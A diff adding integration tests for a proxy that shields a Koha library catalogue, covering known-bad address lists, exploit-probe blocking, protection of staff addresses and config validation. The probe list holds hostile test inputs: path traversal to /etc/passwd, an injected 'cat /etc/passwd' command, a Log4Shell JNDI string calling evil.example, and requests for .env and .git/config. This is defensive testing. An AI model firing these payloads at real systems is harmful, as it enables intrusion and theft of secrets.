@@ -76,6 +76,19 @@ try:
     s, h, b = req("/cgi-bin/koha/opac-main.pl")
     check("home page is proxied untouched", s == 200 and json.loads(b)["path"] == "/opac/opac-main.pl", f"{s} {b[:80]}")
     check("Host and X-Forwarded-For reach Koha", (lambda hh: hh.get("host") == "catalog.example.org" and hh.get("x-forwarded-for") == "203.0.113.10")({k.lower(): v for k, v in json.loads(b)["headers"].items()}))
+    bare = {"X-Forwarded-For": None, "X-Forwarded-Proto": None, "Host": "localhost"}
+    setup_ua = "Mozilla/5.0 (koha-sentinel setup)"
+    check("the setup script's own check reaches Koha", req("/cgi-bin/koha/opac-main.pl", ua=setup_ua, headers=bare)[0] == 200)
+    req("/cgi-bin/koha/opac-main.pl", ip="203.0.113.250", ua=setup_ua)
+    req("/cgi-bin/koha/opac-main.pl", headers=bare)
+    def logged():
+        events = json.loads(admin("GET", "/api/v1/logs?from=0&to=99999999999")[2])["result"]["events"]
+        return [e["ip"] for e in events if e["ip"] in ("0.0.0.0", "203.0.113.250")]
+    for _ in range(60):
+        if len(logged()) >= 2: break
+        time.sleep(0.1)
+    time.sleep(0.5)
+    check("it is not logged, but a visitor using its name is", sorted(logged()) == ["0.0.0.0", "203.0.113.250"], str(logged()))
     s, h, b = req(SEARCH)
     check("first search gets the challenge page", s == 200 and "data-challenge" in b and h.get("Cache-Control") == "no-store", f"{s}")
     (s, h, _), ch, nonce, redir = solve_challenge(b, "203.0.113.10")
@@ -680,6 +693,94 @@ try:
     check("off looks for nothing", req(XSS, ip=IP, cookie=cookie)[0] == 200 and not hits(at))
     cfg["policy"].pop("injection")
 
+    print("Known-bad networks, exploit probes and staff addresses")
+    mode = cfg["server"]["mode"]; before = json.loads(json.dumps(cfg))
+    # Earlier tests set off a spike on a fast machine; it is not wanted here.
+    cfg["adaptive"]["enabled"] = False; admin("POST", "/api/v1/attack", {"on": False})
+    def use(**policy):
+        """Saves like the plugin does; returns (status, {code: level})."""
+        cfg["server"]["mode"] = policy.pop("mode", "enforce")
+        cfg["policy"].update(policy)
+        s, _, b = admin("PUT", "/api/v1/config", cfg)
+        return s, {c["code"]: c["level"] for c in json.loads(b).get("checks", [])}
+    def noted(since, rule): return [e for e in json.loads(admin("GET", f"/api/v1/events?since={since}&limit=5000")[2])["events"] if e["rule"] == rule]
+    MAIN = "/cgi-bin/koha/opac-main.pl"
+    BAD = "198.18.5.9"
+    s, codes = use()
+    check("both are off unless chosen", s == 200 and req(MAIN + "?x=../../../../etc/passwd", ip=IP)[0] == 200 and req(MAIN, ip=BAD)[0] == 200)
+    s, codes = use(known_bad={"mode": "watch"})
+    check("the report says when the list is missing", s == 200 and codes.get("no_list") == "warn", str(codes))
+    open(os.path.join(SHARED, "known-bad.txt"), "w").write("# Spamhaus DROP\n198.18.5.0/24\n203.0.113.10/32\n")
+    s, codes = use(known_bad={"mode": "watch"}); at = seq()
+    st = json.loads(admin("GET", "/api/v1/status")[2])
+    check("the list is picked up", st["known_bad"]["entries"] == 2 and st["known_bad"]["ready"] and "no_list" not in codes, str(st["known_bad"]))
+    check("Watch only lets a listed address through and notes it", '"path"' in req(MAIN, ip=BAD)[2] and [e["monitor"] for e in noted(at, "known-bad")] == [True])
+    use(known_bad={"mode": "check"})
+    s, h, b = req(MAIN, ip=BAD)
+    check("Check asks for the browser check on any page", "data-challenge" in b)
+    (s, h, _), *_ = solve_challenge(b, BAD)
+    check("and a pass gets in", '"path"' in req(MAIN, ip=BAD, cookie=h["Set-Cookie"].split(";")[0])[2])
+    s, codes = use(known_bad={"mode": "block"})
+    check("the report counts people the rule would have refused", codes.get("people_known_bad") == "warn", str(codes))
+    check("Block refuses it, and nobody else", req(MAIN, ip=BAD)[0] == 403 and req(MAIN, ip="198.18.6.9")[0] == 200)
+    cfg["policy"]["allow_cidrs"].append(BAD); use()
+    check("the allow list wins", req(MAIN, ip=BAD)[0] == 200)
+    cfg["policy"]["allow_cidrs"].pop(); use(known_bad={"mode": "off"})
+    PROBES = [("/cgi-bin/koha/errors/404.pl", {"X-Sentinel-Request": "GET /.env HTTP/1.1"}), ("/cgi-bin/koha/errors/403.pl", {"X-Sentinel-Request": "GET /.git/config HTTP/1.1"}),
+              (MAIN + "?p=" + urllib.parse.quote("../../../../etc/passwd"), {}), ("/cgi-bin/koha/opac-search.pl?q=" + urllib.parse.quote("x;cat /etc/passwd"), {}), (MAIN, {"User-Agent": "${jndi:ldap://evil.example/a}"})]
+    s, codes = use(probes={"mode": "watch"}); at = seq()
+    got = [req(p, ip=f"198.18.7.{i}", cookie=None, headers=h)[0] for i, (p, h) in enumerate(PROBES)]
+    ev = noted(at, "exploit-probe")
+    check("Watch only notes every probe and refuses none", 403 not in got and len(ev) == len(PROBES) and all(e["monitor"] for e in ev), f"{got} {ev}")
+    check("a probe for a missing file is logged under the address asked for", {"/.env", "/.git/config"} <= {e["path"] for e in ev}, str([e["path"] for e in ev]))
+    s, codes = use(probes={"mode": "block"}); at = seq()
+    check("Block after watching is reported as such", codes.get("watched_probes") == "ok", str(codes))
+    got = [req(p, ip=f"198.18.8.{i}", headers=h)[0] for i, (p, h) in enumerate(PROBES)]
+    check("Block refuses the first try", got == [403] * len(PROBES), str(got))
+    check("a missing cover or old link is still just not found", req("/cgi-bin/koha/errors/404.pl", ip="198.18.9.1", headers={"X-Sentinel-Request": "GET /covers/12.html HTTP/1.1"})[0] != 403)
+    check("Koha never sees the extra header", "sentinel" not in req(MAIN, ip="198.18.9.2", headers={"X-Sentinel-Request": "GET / HTTP/1.1"})[2].lower())
+    for q in ("Cats; dogs", "Simon & Schuster", "C++ | Rust", "etc/passwd: a history", "../"):
+        check(f"a search for {q} still works", '"path"' in req("/cgi-bin/koha/opac-search.pl?q=" + urllib.parse.quote(q), ip=IP, cookie=cookie)[2])
+    cfg["policy"]["not_found_block"] = {"enabled": True, "after": 3, "window_secs": 600, "block_secs": 3600}; use()
+    for p in ("/.env", "/.git/config", "/wp-login.php"): req("/cgi-bin/koha" + p, ip="198.18.10.1")
+    check("someone who keeps probing is blocked altogether", banned("198.18.10.1/32"))
+
+    def staff(ip, **more): return json.loads(admin("POST", "/api/v1/staff", {"forwarded": ip, **more})[2])
+    STAFF = "198.18.20.5"
+    check("a staff address is remembered", staff(STAFF, library=["198.18.21.0/28"])["noted"] == STAFF)
+    check("a relay never is", staff("127.0.0.1")["noted"] is None)
+    for p in ("/.env", "/.git/config", "/wp-login.php", "/x.php/.env"): req("/cgi-bin/koha" + p, ip=STAFF)
+    trap = re.search(r'/cgi-bin/koha/opac-archive-[^"]+', req("/cgi-bin/koha/opac-html.pl", ip="198.18.9.3")[2])
+    if trap: req(trap.group(0), ip="198.18.21.3")
+    check("nothing automatic blocks it", trap and not banned(STAFF + "/32") and not banned("198.18.21.3/32") and req(MAIN, ip=STAFF)[0] == 200)
+    open(os.path.join(SHARED, "known-bad.txt"), "w").write("198.18.20.0/24\n198.18.22.0/24\n"); os.utime(os.path.join(SHARED, "known-bad.txt"), (time.time() + 5,) * 2)
+    use(known_bad={"mode": "block"})
+    check("not even the known-bad list", req(MAIN, ip=STAFF)[0] == 200 and req(MAIN, ip="198.18.22.1")[0] == 403)
+    s, _, b = admin("POST", "/api/v1/bans", {"target": "198.18.20.0/24"})
+    check("nor can it be blocked by hand", s == 400 and "staff" in b, b)
+    good = json.dumps(cfg)
+    def refused_cfg(name, change, words="staff"):
+        """Every way in must refuse it and leave the running settings alone."""
+        broken = json.loads(good); change(broken)
+        r = json.loads(admin("POST", "/api/v1/config/validate", broken)[2])
+        s, _, b = admin("PUT", "/api/v1/config", broken)
+        open(cfg_path, "w").write(json.dumps(broken)); s2, _, b2 = admin("POST", "/api/v1/reload")
+        cand = os.path.join(work, "cand.json"); json.dump(broken, open(cand, "w"))
+        cli = subprocess.run([BIN, "check", "--config", cand, "--state", work], capture_output=True, text=True)
+        open(cfg_path, "w").write(good)
+        check(name, not r["ok"] and s == 400 and s2 == 400 and words in b and words in b2 and cli.returncode == 1 and words in cli.stderr and req(MAIN, ip=STAFF)[0] == 200, f"{r} {s} {b} {s2} {b2} {cli}")
+    refused_cfg("settings that block a staff address are refused", lambda c: c["policy"]["deny_cidrs"].append("198.18.20.0/24"))
+    refused_cfg("a rule that blocks a branch is refused", lambda c: c["rules"].insert(0, {"name": "oops", "action": "deny", "cidrs": ["198.18.21.0/24"]}))
+    refused_cfg("a rule that refuses every page is refused", lambda c: c["rules"].insert(0, {"name": "oops", "action": "deny", "path_prefix": ["/cgi-bin/koha/opac-main.pl"]}), "")
+    refused_cfg("a setting it does not know is refused", lambda c: c["policy"].update(nonsense=1), "nonsense")
+    refused_cfg("alerts without an address are refused", lambda c: c.update(alerts={"enabled": True, "to": []}), "address")
+    risky = json.loads(good); risky["policy"]["deny_cidrs"].append("198.18.20.0/24"); risky["server"]["mode"] = "monitor"
+    r = json.loads(admin("POST", "/api/v1/config/validate", risky)[2])
+    check("in Watch only the same is a warning", r["ok"] and any(c["code"] == "staff_would_block" for c in r["checks"]), str(r))
+    risky["server"]["mode"] = "off"
+    check("Off is always accepted", json.loads(admin("POST", "/api/v1/config/validate", risky)[2])["ok"])
+    cfg = before; cfg["server"]["mode"] = mode; json.dump(cfg, open(cfg_path, "w")); admin("POST", "/api/v1/reload")
+
     NEW33 = "opac-serial-issues|opac-imageviewer|opac-course-reserves|opac-course-details|opac-browser|opac-tags_subject|opac-overdrive-search|"
     old = json.loads(json.dumps(cfg))
     old["rules"] = [r for r in old["rules"] if r["name"] not in ("browser-headers", "no-language", "oai-rate", "oai", "login-rate")]
@@ -789,6 +890,37 @@ try:
         try: admin("GET", "/api/v1/status"); break
         except Exception: time.sleep(0.05)
     check("blocks left over from Watch only are dropped at start, others kept", not banned("203.0.113.70/32") and banned("203.0.113.71/32"))
+
+    print("Starting with settings that can't be used")
+    def start(text, name):
+        """Restarts on this settings file; returns the status, or None."""
+        procs[1].terminate(); procs[1].wait(timeout=10)
+        open(cfg_path, "w").write(text)
+        procs[1] = subprocess.Popen([BIN, "run", "--config", cfg_path], stderr=open(os.path.join(work, name), "w"))
+        for _ in range(100):
+            try: return json.loads(admin("GET", "/api/v1/status")[2])
+            except Exception: time.sleep(0.05)
+    cfg["server"]["mode"] = "enforce"; good = json.dumps(cfg)
+    st = start(good, "gate4.log")
+    check("good settings start without a complaint", st and st["mode"] == "enforce" and not st["problem"], str(st)[:200])
+    broken = json.loads(good); broken["policy"]["difficulty_typo"] = 1
+    for name, text in (("a setting it does not know", json.dumps(broken)), ("a file cut in half", good[: len(good) // 2]), ("an empty file", "")):
+        st = start(text, "gate5.log")
+        check(f"{name}: the last good settings are used and the problem is shown", st and st["mode"] == "enforce" and "can't be used" in (st["problem"] or "") and req("/cgi-bin/koha/opac-main.pl", ip="198.18.30.1")[0] == 200, str(st)[:300])
+    locked = json.loads(good); locked["policy"]["deny_cidrs"].append("198.18.20.0/24")
+    st = start(json.dumps(locked), "gate6.log")
+    check("settings edited by hand that would shut staff out are not used", st and "staff" in (st["problem"] or "") and req("/cgi-bin/koha/opac-main.pl", ip="198.18.20.5")[0] == 200, str(st)[:300])
+    start(good, "gate7.log"); open(cfg_path, "w").write(json.dumps(broken))
+    out = subprocess.run([BIN, "emergency-off", "--config", cfg_path], capture_output=True, text=True)
+    check("the emergency switch works on a broken file too", out.returncode == 0 and json.loads(admin("GET", "/api/v1/status")[2])["mode"] == "off", out.stdout + out.stderr)
+    st = start(open(cfg_path).read(), "gate8.log")
+    check("and it stays off after a restart", st and st["mode"] == "off", str(st)[:200])
+    procs[1].terminate(); procs[1].wait(timeout=10); os.unlink(os.path.join(work, "config.last-good.json"))
+    broken["server"]["mode"] = "enforce"
+    st = start(json.dumps(broken), "gate9.log")
+    check("with no good settings to fall back on, everyone is let through", st and st["mode"] == "off" and st["problem"] and req("/cgi-bin/koha/opac-search.pl?q=a", ip="198.18.30.2", ua="GPTBot")[0] == 200, str(st)[:300])
+    s, _, b = admin("PUT", "/api/v1/config", cfg)
+    check("saving good settings again clears the problem", s == 200 and json.loads(admin("GET", "/api/v1/status")[2])["problem"] is None, b)
 finally:
     for p in procs:
         if p.poll() is None: p.terminate()
